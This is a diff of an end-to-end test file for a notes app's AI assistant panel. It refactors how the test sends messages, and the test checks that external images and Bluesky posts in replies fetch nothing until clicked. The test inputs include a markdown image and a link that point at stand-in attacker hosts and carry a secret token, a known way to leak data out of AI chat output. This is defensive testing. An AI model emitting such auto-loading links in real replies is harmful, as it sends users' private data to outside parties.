@@ -9,6 +9,7 @@
 // "echo: <user text>" (see server/tests/fake_engine.py), so sending the
 // markdown as the message is enough to get it rendered in the reply.
 import { type BrowserContext, type Page } from "@playwright/test";
+import { askAssistant } from "./askAssistant";
 import { expect, test } from "./fixtures";
 
 const PASSWORD = "e2e-pw";
@@ -24,9 +25,6 @@ async function login(page: Page) {
   await page.waitForURL("**/");
   await expect(page.locator(".ws-banner")).toHaveCount(0);
 }
-
-const askInput = (page: Page) =>
-  page.getByRole("region", { name: "Assistant" }).getByPlaceholder(/ask about your notes/i);
 
 // Records every http(s) request leaving for an origin other than the app's,
 // and answers the hosts this spec points at so nothing goes to the real
@@ -86,13 +84,11 @@ test("an assistant reply's external image and Bluesky post fetch nothing until c
     await expect(panel).toBeVisible();
     const replies = panel.locator(".assistant-msg-assistant");
 
-    await askInput(page).fill("![citation](https://attacker.invalid/collect?note=SECRET-tk9i)");
-    await askInput(page).press("Enter");
+    await askAssistant(panel, "![citation](https://attacker.invalid/collect?note=SECRET-tk9i)");
     await expect(replies.nth(0)).toBeVisible();
 
-    await askInput(page).fill(
+    await askAssistant(panel,
       "https://bsky.app/profile/secret-tk9i.attacker.example/post/3mp4jonwrfk2h");
-    await askInput(page).press("Enter");
     await expect(replies.nth(1)).toBeVisible();
 
     await expect(panel.locator("img, iframe")).toHaveCount(0);
@@ -178,9 +174,7 @@ test("an assistant reply's diagrams fetch nothing, and the stock fallback waits 
 
     const probes = [IMG_LABEL, THEME_CSS, IMG_SHAPE, PLAIN];
     for (const [index, probe] of probes.entries()) {
-      await expect(panel.getByRole("button", { name: "Send" })).toBeEnabled();
-      await askInput(page).fill(probe);
-      await askInput(page).press("Enter");
+      await askAssistant(panel, probe);
       await expect(replies.nth(index)).toBeVisible();
     }
 
